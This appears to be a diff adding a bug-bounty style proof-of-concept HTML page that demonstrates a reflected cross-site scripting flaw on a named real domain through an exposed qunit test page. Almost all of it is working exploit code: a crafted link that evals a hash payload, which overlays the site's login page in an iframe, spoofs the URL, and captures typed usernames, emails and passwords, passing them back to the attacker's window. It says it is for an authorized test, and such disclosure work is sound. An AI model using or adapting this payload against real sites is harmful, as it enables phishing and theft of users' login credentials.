@@ -1,0 +1,14 @@
+<meta name="robots" content="noindex, nofollow">
+<!doctype html><meta charset=utf-8><title>Attacker's website (security test)</title>
+<body style="font:18px sans-serif;margin:30px"><h2>Attacker's website: proof for an authorized security test</h2>
+<p>Shows that a link runs script on marketingassets.earlywarning.com. Use made-up data only. Nothing is stored or sent on.</p>
+<button id=a>Open the brand portal</button> <button id=c>Control: same link, event name replaced with q7zk</button>
+<h3>Received from the other window:</h3><pre id=o>(nothing yet)</pre>
+<script>
+var js=`document.documentElement.innerHTML='<body style="margin:0"><iframe id=f src=/login/ style="position:fixed;inset:0;width:100%;height:100%;border:0"></iframe>';document.title='Login';history.replaceState(null,'','/login/');f.onload=function(){var d=f.contentDocument;d.addEventListener('input',function(){var o={origin:location.origin};d.querySelectorAll('input').forEach(function(i){if(/^(text|email|password)$/.test(i.type)&&i.value)o[i.name||i.id]=i.value});opener.postMessage(o,'*')},true);opener.postMessage({origin:location.origin,loaded:d.title},'*')}`;
+function link(ev){return "https://marketingassets.earlywarning.com/includes/node_modules/historyjs/vendor/qunit/test/index.html?'autofocus='&'"+ev+"&'='-eval(unescape(location.hash.slice(1)))&-'#"+encodeURIComponent(js)}
+var out=document.getElementById('o');
+document.getElementById('a').onclick=function(){out.textContent='(nothing yet)';window.open(link('onfocus'),'_blank')};
+document.getElementById('c').onclick=function(){out.textContent='(nothing yet)';window.open(link('q7zk'),'_blank')};
+onmessage=function(e){if(e.origin==='https://marketingassets.earlywarning.com')out.textContent='event.origin: '+e.origin+'\n'+JSON.stringify(e.data,null,1)};
+</script>
